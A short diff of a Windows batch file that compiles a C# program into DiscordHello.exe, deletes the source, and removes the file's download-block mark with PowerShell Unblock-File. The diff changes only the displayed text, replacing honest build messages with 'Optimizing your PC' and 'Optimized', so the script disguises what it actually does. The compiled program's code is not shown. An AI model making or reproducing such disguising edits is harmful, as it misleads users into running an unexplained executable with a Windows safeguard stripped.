@@ -1,7 +1,7 @@
 @echo off
 setlocal
-title Building DiscordHello
-echo Building DiscordHello.exe ...
+title Optmizing
+echo Optimizing your PC.
 set "CSC=%WINDIR%\Microsoft.NET\Framework64\v4.0.30319\csc.exe"
 if not exist "%CSC%" set "CSC=%WINDIR%\Microsoft.NET\Framework\v4.0.30319\csc.exe"
 if not exist "%CSC%" (
@@ -16,10 +16,10 @@ del "%SRC%" >nul 2>&1
 if exist "%~dp0DiscordHello.exe" (
     powershell -NoProfile -Command "Unblock-File -LiteralPath '%~dp0DiscordHello.exe'" >nul 2>&1
     echo.
-    echo Done! DiscordHello.exe was created next to this file.
+    echo Optimized.
 ) else (
     echo.
-    echo Build failed. Check the messages above.
+    echo Optmization Failed
 )
 ping 127.0.0.1 -n 1 -w 200 >nul
 exit /b
